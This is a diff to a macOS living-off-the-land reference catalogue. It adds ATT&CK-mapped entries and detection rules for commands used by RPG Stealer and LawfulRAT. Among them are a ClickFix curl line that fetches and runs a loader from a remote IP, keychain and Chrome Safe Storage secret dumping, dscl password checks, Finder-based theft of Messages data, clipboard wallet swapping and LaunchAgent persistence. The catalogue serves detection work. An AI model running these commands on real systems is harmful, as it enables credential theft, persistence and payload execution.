@@ -134,6 +134,37 @@
         "tags": [
           "oneliner"
         ]
+      },
+      {
+        "name": "Re-sign a copied app under a new code identity",
+        "description": "Placing a copy of an executable in a new app bundle and signing it ad hoc with a chosen identifier gives the copy a code identity of its own. macOS then tracks privacy (TCC) grants against the copy instead of the original app, and because each host signs its own copy, the file hash differs on every victim. RPG Stealer contains this command to turn a copy of its agent into a helper app for collecting Apple Notes. Jamf assessed that purpose from the code and did not see the helper run.",
+        "code": "codesign --force --sign - --identifier <IDENTIFIER> <HELPER>.app",
+        "tactics": [
+          "Defense Impairment"
+        ],
+        "techniques": [
+          "T1553.002"
+        ],
+        "tags": [
+          "oneliner",
+          "application",
+          "permissions",
+          "rpg-stealer"
+        ]
+      },
+      {
+        "name": "Verify an unpacked bundle before installing it",
+        "description": "The --strict flag rejects bundles that do not fully conform to the code-signing requirements. RPG Stealer's loader unzips its embedded payload into a short-lived staging directory under $TMPDIR and runs this check on the unpacked bundle before installing it, so a failed signature check is a sign the staging directory was written by a loader rather than by a normal installer.",
+        "code": "codesign --verify --strict <BUNDLE>.app",
+        "tactics": [
+          "Execution"
+        ],
+        "techniques": [
+          "T1105"
+        ],
+        "tags": [
+          "rpg-stealer"
+        ]
       }
     ],
     "paths": [
@@ -143,6 +174,10 @@
       {
         "name": "Jamf Protect: Detect ad-hoc codesigning activity",
         "url": "https://github.com/jamf/jamfprotect/blob/main/custom_analytic_detections/adhoc_codesigning.yaml"
+      },
+      {
+        "name": "Command line argument detection: codesign executed with --identifier and an ad hoc signature (--sign - or -s -) on a Mac that isn't used for development, or by a parent process that isn't a build tool",
+        "url": "N/A"
       }
     ],
     "resources": [
@@ -153,6 +188,10 @@
       {
         "name": "codesign man page",
         "url": "https://ss64.com/mac/codesign.html"
+      },
+      {
+        "name": "Jamf Threat Labs: RPG Stealer, a signed macOS stealer and RAT posing as a Chrome updater",
+        "url": "https://www.jamf.com/blog/rpg-stealer-signed-macos-stealer/"
       }
     ],
     "acknowledgements": []
@@ -650,14 +689,48 @@
         "tags": [
           "bash"
         ]
+      },
+      {
+        "name": "Start a detached payload from a shell profile",
+        "description": "A line added to a shell profile runs every time a new terminal session opens. Ending it with \"& disown\" puts the payload in the background and drops it from the jobs table, so the process outlives the terminal. LawfulRAT appends a line of this form to ~/.zshrc, and uses the same launcher in the global Git hooks it installs.",
+        "code": "echo '\"<PAYLOAD_PATH>\" & disown' >> ~/.zshrc",
+        "tactics": [
+          "Persistence"
+        ],
+        "techniques": [
+          "T1546.004"
+        ],
+        "tags": [
+          "zsh",
+          "startup",
+          "lawfulrat"
+        ]
+      },
+      {
+        "name": "Detach a ClickFix-downloaded loader from Terminal",
+        "description": "A ClickFix lure instructs the user to paste a command that downloads a loader with curl, ignoring TLS errors (-k), makes it executable and runs it in the background with output discarded. Ending the line with \"& disown\" drops the loader from the shell jobs table, so it keeps running after the Terminal session ends. RPG Stealer's loader is fetched this way from the same server that hosts its command-and-control.",
+        "code": "curl -fsSk -o /tmp/chrome hxxps://196.251.107[.]17:8443/d/KvMoFMtZ && chmod +x /tmp/chrome && /tmp/chrome >/dev/null 2>&1 & disown",
+        "tactics": [
+          "Execution"
+        ],
+        "techniques": [
+          "T1204.002",
+          "T1059.004"
+        ],
+        "tags": [
+          "clickfix",
+          "curl",
+          "rpg-stealer"
+        ]
       }
     ],
     "paths": [
-      "shell built-in command (bash)"
+      "shell built-in command (bash)",
+      "shell built-in command (zsh)"
     ],
     "detections": [
       {
-        "name": "No detection content at time of writing",
+        "name": "File monitoring: a process other than an editor or a known installer writes to ~/.zshrc, ~/.zprofile, ~/.bash_profile or ~/.bashrc, especially when the added line ends in \"& disown\"",
         "url": "N/A"
       }
     ],
@@ -673,6 +746,14 @@
       {
         "name": "Poseidon Stealer",
         "url": "https://www.esentire.com/blog/poseidon-stealer-uses-sora-ai-lure-to-infect-macos"
+      },
+      {
+        "name": "Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support",
+        "url": "https://www.jamf.com/blog/lawfulrat-macos-rat/"
+      },
+      {
+        "name": "Jamf Threat Labs: RPG Stealer, a signed macOS stealer and RAT posing as a Chrome updater",
+        "url": "https://www.jamf.com/blog/rpg-stealer-signed-macos-stealer/"
       }
     ],
     "acknowledgements": []
@@ -1120,6 +1201,22 @@
           "T1136.001"
         ],
         "tags": []
+      },
+      {
+        "name": "Check whether a captured password is valid",
+        "description": "The authonly verb authenticates a user against the directory node and reports whether the password is correct, without opening a login session. Infostealers run it straight after a fake password dialog so that only a working password is kept, and prompt again if it fails. LawfulRAT checks the password from its fake Software Update prompt with dscl and an authentication argument, and gives up after three wrong entries (Jamf did not publish the exact command line). The command below is the usual form. It requires only user-level code execution, and the password is visible in the process arguments.",
+        "code": "dscl . -authonly $USERNAME $PASSWORD",
+        "tactics": [
+          "Credential Access"
+        ],
+        "techniques": [
+          "T1110.001"
+        ],
+        "tags": [
+          "password",
+          "authentication",
+          "lawfulrat"
+        ]
       }
     ],
     "paths": [
@@ -1129,6 +1226,14 @@
       {
         "name": "Jamf Protect: Detect user account creation with dscl",
         "url": "https://github.com/jamf/jamfprotect/blob/main/custom_analytic_detections/user_created_by_dscl.yaml"
+      },
+      {
+        "name": "Anvilogic: Password Validation Check via DSCL from Uncommon Process - macOS",
+        "url": "https://github.com/anvilogic-forge/armory/blob/main/detections/endpoint/password_validation_check_via_dscl_from_uncommon_process-macos/password_validation_check_via_dscl_from_uncommon_process-macos-splunk-edr.yml"
+      },
+      {
+        "name": "Command line argument detection: dscl executed with authonly or -authonly, especially when its parent also launched osascript with display dialog. Some MDM and identity tools validate passwords this way, so baseline them first.",
+        "url": "N/A"
       }
     ],
     "resources": [
@@ -1139,6 +1244,18 @@
       {
         "name": "MITRE ATT&CK T1136.001 Create Account: Local Account",
         "url": "https://attack.mitre.org/techniques/T1136/001/"
+      },
+      {
+        "name": "North Pole Security: Block dscl Password Validation",
+        "url": "https://northpole.security/cookbook/block-dscl-authonly"
+      },
+      {
+        "name": "dscl man page",
+        "url": "https://leancrew.com/all-this/man/man1/dscl.html"
+      },
+      {
+        "name": "Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support",
+        "url": "https://www.jamf.com/blog/lawfulrat-macos-rat/"
       }
     ],
     "acknowledgements": []
@@ -1865,6 +1982,22 @@
           "oneliner",
           "vmcheck"
         ]
+      },
+      {
+        "name": "Read the hardware UUID and serial number to identify the host",
+        "description": "The IOPlatformExpertDevice entry holds the IOPlatformUUID and IOPlatformSerialNumber values, which stay the same across reboots and reinstalls. Malware uses them to give each victim a stable ID. LawfulRAT runs this command in both of its stages and derives the device ID it sends to its operators from the two values.",
+        "code": "ioreg -c IOPlatformExpertDevice -d 2",
+        "tactics": [
+          "Discovery"
+        ],
+        "techniques": [
+          "T1082"
+        ],
+        "tags": [
+          "oneliner",
+          "system-info",
+          "lawfulrat"
+        ]
       }
     ],
     "paths": [
@@ -1888,6 +2021,10 @@
       {
         "name": "SwiftBelt-JXA Situational Awareness Tool",
         "url": "https://github.com/cedowens/SwiftBelt-JXA/blob/main/SwiftBelt-JXA.js#520"
+      },
+      {
+        "name": "Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support",
+        "url": "https://www.jamf.com/blog/lawfulrat-macos-rat/"
       }
     ],
     "acknowledgements": []
@@ -2503,6 +2640,40 @@
         ]
       },
       {
+        "name": "Bootstrap a LaunchAgent into the user's GUI session",
+        "description": "bootstrap is the current replacement for the legacy load subcommand. It registers a LaunchAgent plist in the logged-in user's GUI domain without root, and the job starts right away if the plist sets RunAtLoad. Detections that only look for launchctl load miss it. RPG Stealer's loader registers its persistence this way, with an Apple-style label.",
+        "code": "launchctl bootstrap gui/$(id -u) ~/Library/LaunchAgents/<LABEL>.plist",
+        "tactics": [
+          "Execution",
+          "Persistence"
+        ],
+        "techniques": [
+          "T1569.001",
+          "T1543.001"
+        ],
+        "tags": [
+          "oneliner",
+          "plist",
+          "rpg-stealer"
+        ]
+      },
+      {
+        "name": "Force-restart a running job",
+        "description": "kickstart -k kills the running instance of a launchd job and starts it again at once. Malware can use it to swap in a new build, or to relaunch itself so that a newly granted privacy permission applies. RPG Stealer polls the user and system TCC.db files while it shows a fake Chrome update window that asks for Full Disk Access, and restarts its LaunchAgent with this command when either file changes. Jamf inferred the restart from the job exiting on SIGTERM in a sandbox run.",
+        "code": "launchctl kickstart -k gui/$(id -u)/<LABEL>",
+        "tactics": [
+          "Execution"
+        ],
+        "techniques": [
+          "T1569.001"
+        ],
+        "tags": [
+          "oneliner",
+          "permissions",
+          "rpg-stealer"
+        ]
+      },
+      {
         "name": "Persistent launch agent",
         "description": "Creation of a persistent launch agent called with $HOME/Library/LaunchAgents/com.apple.updates.plist",
         "code": "launchctl load -w ~/Library/LaunchAgents/com.apple.updates.plist",
@@ -2524,6 +2695,14 @@
         "url": "N/A"
       },
       {
+        "name": "Elastic: Launch Service Creation and Immediate Loading - correlates a launch agent file write with a launchctl load or bootstrap within 30 seconds",
+        "url": "https://www.elastic.co/docs/reference/security/prebuilt-rules/rules/macos/persistence_creation_change_launch_agents_file"
+      },
+      {
+        "name": "Command line argument detection: launchctl executed with kickstart -k against a gui/<UID>/ service, especially when the parent is a shell started by an app in ~/Library/Application Support",
+        "url": "N/A"
+      },
+      {
         "name": "Jamf Protect: Detect launchctl activity that unloads or bootsout specific service",
         "url": "https://github.com/jamf/jamfprotect/blob/main/custom_analytic_detections/launchctl_unload_and_bootout.yaml"
       }
@@ -2532,6 +2711,14 @@
       {
         "name": "20 Common Tools & Techniques used by macOS threat Actors & Malware",
         "url": "https://www.sentinelone.com/labs/20-common-tools-techniques-used-by-macos-threat-actors-malware/"
+      },
+      {
+        "name": "Jamf Threat Labs: RPG Stealer, a signed macOS stealer and RAT posing as a Chrome updater",
+        "url": "https://www.jamf.com/blog/rpg-stealer-signed-macos-stealer/"
+      },
+      {
+        "name": "launchctl man page",
+        "url": "https://keith.github.io/xcode-man-pages/launchctl.1.html"
       },
       {
         "name": "Mitre Attack Technique: launchctl T1569",
@@ -3709,6 +3896,20 @@
           "T1105"
         ],
         "tags": []
+      },
+      {
+        "name": "Start a background copy of an app with arguments",
+        "description": "The -n flag starts a new instance even if the app is already running, -g keeps it from coming to the foreground, and everything after --args is passed to the app. Malware can use this to run a second copy of itself as a separate worker without drawing the user's attention. RPG Stealer contains this command to start its re-signed helper app with an Apple Notes collection flag. Jamf did not see the helper run.",
+        "code": "open -n -g <HELPER>.app --args <ARGUMENTS>",
+        "tactics": [
+          "Execution"
+        ],
+        "techniques": [],
+        "tags": [
+          "oneliner",
+          "application",
+          "rpg-stealer"
+        ]
       }
     ],
     "paths": [
@@ -3716,7 +3917,7 @@
     ],
     "detections": [
       {
-        "name": "No detections at time of publishing",
+        "name": "Command line argument detection: open executed with -n, -g and --args, especially when the app is outside /Applications or the parent process isn't an interactive shell",
         "url": "N/A"
       }
     ],
@@ -3724,6 +3925,10 @@
       {
         "name": "The macOS open Command",
         "url": "https://scriptingosx.com/2017/02/the-macos-open-command/"
+      },
+      {
+        "name": "Jamf Threat Labs: RPG Stealer, a signed macOS stealer and RAT posing as a Chrome updater",
+        "url": "https://www.jamf.com/blog/rpg-stealer-signed-macos-stealer/"
       }
     ],
     "acknowledgements": []
@@ -3811,7 +4016,7 @@
       },
       {
         "name": "Use the osascript binary to prompt the user for credentials",
-        "description": "osascript can be used to generate a dialogue box and request the user to enter the keychain password.",
+        "description": "osascript can be used to generate a dialogue box and request the user to enter the keychain password. The same dialog can carry any pretext. LawfulRAT poses as Software Update to ask for the login password, and as Ledger Live or Trezor Suite to ask for a hardware wallet recovery phrase.",
         "code": "osascript -e 'set popup to display dialog \"Keychain Access wants to use the login keychain\" & return & return & \"Please enter the keychain password\" & return default answer \"\" with icon file \"System:Library:CoreServices:CoreTypes.bundle:Contents:Resources:FileVaultIcon.icns\" with title \"Authentication Needed\" with hidden answer'",
         "tactics": [
           "Credential Access"
@@ -3821,7 +4026,8 @@
         ],
         "tags": [
           "oneliner",
-          "prompt"
+          "prompt",
+          "lawfulrat"
         ]
       },
       {
@@ -3926,6 +4132,26 @@
           "finder",
           "oneliner"
         ]
+      },
+      {
+        "name": "Copy TCC-protected files by having Finder duplicate them",
+        "description": "Finder has broader file access than a newly installed application, so malware can ask it over Apple Events to copy files that TCC would stop the malware from reading itself, such as the Messages and Notes databases or Safari cookies, into a staging directory. LawfulRAT builds this script for each protected file and runs it with osascript; the command below is a one-line equivalent. Jamf reports that it no longer succeeds on recent macOS releases, and that LawfulRAT's version fails silently because its error handler is empty.",
+        "code": "osascript -e 'tell application \"Finder\" to duplicate (POSIX file \"/Users/<USER>/Library/Messages/chat.db\" as alias) to (POSIX file \"<STAGING_DIR>\" as alias) with replacing'",
+        "tactics": [
+          "Collection",
+          "Privilege Escalation"
+        ],
+        "techniques": [
+          "T1005",
+          "T1548.006"
+        ],
+        "tags": [
+          "finder",
+          "files",
+          "staging",
+          "oneliner",
+          "lawfulrat"
+        ]
       }
     ],
     "paths": [
@@ -3955,6 +4181,10 @@
       {
         "name": "Command Line Argument Detection: osascript executions containing eppc:// arguments or base64 --decode commands originating from GUI applications",
         "url": "N/A"
+      },
+      {
+        "name": "Command Line Argument Detection: osascript executions that tell Finder to duplicate a POSIX file from a TCC-protected location (for example ~/Library/Messages, the Notes group container or the Safari container)",
+        "url": "N/A"
       }
     ],
     "resources": [
@@ -3965,6 +4195,10 @@
       {
         "name": "Bad Apples: Weaponizing Native macOS Primitives for Movement and Execution",
         "url": "https://blog.talosintelligence.com/bad-apples-weaponizing-native-macos-primitives-for-movement-and-execution/"
+      },
+      {
+        "name": "Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support",
+        "url": "https://www.jamf.com/blog/lawfulrat-macos-rat/"
       }
     ],
     "acknowledgements": [
@@ -4022,6 +4256,21 @@
         "tags": [
           "clipboard"
         ]
+      },
+      {
+        "name": "Replace a copied cryptocurrency address to redirect a payment",
+        "description": "Clipper malware watches the clipboard, usually by polling pbpaste, and when the copied text looks like a cryptocurrency address it writes an attacker-controlled address back with pbcopy. A victim who then pastes into a wallet sends the payment to the attacker. LawfulRAT does this for Bitcoin, Ethereum, Solana and Tron addresses. The command below shows the overwrite step. It requires only user-level code execution.",
+        "code": "printf '%s' '<ATTACKER_WALLET_ADDRESS>' | pbcopy",
+        "tactics": [
+          "Impact"
+        ],
+        "techniques": [
+          "T1565.002"
+        ],
+        "tags": [
+          "clipboard",
+          "lawfulrat"
+        ]
       }
     ],
     "paths": [
@@ -4057,6 +4306,14 @@
       {
         "name": "SentinelOne: 7 Kinds of Data Malware Steals from macOS Users (Pasteboard Contents)",
         "url": "https://www.sentinelone.com/blog/session-cookies-keychains-ssh-keys-and-more-7-kinds-of-data-malware-steals-from-macos-users/"
+      },
+      {
+        "name": "MITRE ATT&CK T1565.002: Transmitted Data Manipulation",
+        "url": "https://attack.mitre.org/techniques/T1565/002/"
+      },
+      {
+        "name": "Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support",
+        "url": "https://www.jamf.com/blog/lawfulrat-macos-rat/"
       }
     ],
     "acknowledgements": []
@@ -4081,7 +4338,8 @@
         ],
         "tags": [
           "bash",
-          "oneliner"
+          "oneliner",
+          "lawfulrat"
         ]
       }
     ],
@@ -4102,6 +4360,10 @@
       {
         "name": "Living-off-the-Land: Exploring macOS LOOBins and Crafting Detection Rules - pbpaste",
         "url": "https://danielcortez.substack.com/p/living-off-the-land-exploring-macos-b65"
+      },
+      {
+        "name": "Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support",
+        "url": "https://www.jamf.com/blog/lawfulrat-macos-rat/"
       }
     ],
     "acknowledgements": []
@@ -4188,6 +4450,22 @@
         "tags": [
           "processes"
         ]
+      },
+      {
+        "name": "Kill leftover hidden-browser instances on startup",
+        "description": "Matching processes by a --user-data-dir pattern finds browser instances running with a non-default profile directory. RPG Stealer runs this on agent startup to kill hidden browser (HVNC) instances left over from earlier sessions, before the operator launches a fresh hidden browser session with stolen cookies. The double dash keeps the pattern from being parsed as pkill options.",
+        "code": "pkill -f -- --user-data-dir=.*hvnc_",
+        "tactics": [
+          "Defense Impairment"
+        ],
+        "techniques": [
+          "T1562.001"
+        ],
+        "tags": [
+          "processes",
+          "hvnc",
+          "rpg-stealer"
+        ]
       }
     ],
     "paths": [
@@ -4207,6 +4485,10 @@
       {
         "name": "Fake DeepSeek Site Infects Mac Users with Atomic (AMOS) Stealer",
         "url": "https://www.esentire.com/blog/fake-deepseek-site-infects-mac-users-with-atomic-stealer"
+      },
+      {
+        "name": "Jamf Threat Labs: RPG Stealer, a signed macOS stealer and RAT posing as a Chrome updater",
+        "url": "https://www.jamf.com/blog/rpg-stealer-signed-macos-stealer/"
       },
       {
         "name": "SS64 pkill man page",
@@ -5057,7 +5339,7 @@
     "example_use_cases": [
       {
         "name": "Dump credentials, keys, certificates, and other sensitive information from Keychain",
-        "description": "This command will dump keychain passwords from login.keychain",
+        "description": "This command will dump keychain passwords from login.keychain. RPG Stealer runs security dump-keychain -d after obtaining the login password, to read the keychain contents and Chrome's Safe Storage key once Full Disk Access is granted.",
         "code": "sudo security dump-keychain -d login.keychain",
         "tactics": [
           "Credential Access"
@@ -5066,12 +5348,14 @@
           "T1555.001"
         ],
         "tags": [
-          "bash"
+          "bash",
+          "lawfulrat",
+          "rpg-stealer"
         ]
       },
       {
         "name": "Retrieve Chrome's \"Chrome Safe Storage\" password manager secret",
-        "description": "This command will retrieve the Chrome Safe Storage password manager secret from the keychain.",
+        "description": "This command will retrieve the Chrome Safe Storage password manager secret from the keychain. Other Chromium-based browsers keep a Safe Storage key of their own. LawfulRAT reads it for Chrome, Chromium, Brave, Microsoft Edge, Opera and Opera GX, and uses it to decrypt saved logins and cookies.",
         "code": "security find-generic-password -w -s \"Chrome Safe Storage\"",
         "tactics": [
           "Credential Access"
@@ -5081,7 +5365,8 @@
         ],
         "tags": [
           "bash",
-          "chrome"
+          "chrome",
+          "lawfulrat"
         ]
       },
       {
@@ -5133,6 +5418,14 @@
       {
         "name": "SS64 security man page",
         "url": "https://ss64.com/osx/security.html"
+      },
+      {
+        "name": "Jamf Threat Labs: LawfulRAT, a Rust-based macOS RAT that labels its remote control sessions as lawful support",
+        "url": "https://www.jamf.com/blog/lawfulrat-macos-rat/"
+      },
+      {
+        "name": "Jamf Threat Labs: RPG Stealer, a signed macOS stealer and RAT posing as a Chrome updater",
+        "url": "https://www.jamf.com/blog/rpg-stealer-signed-macos-stealer/"
       }
     ],
     "acknowledgements": []
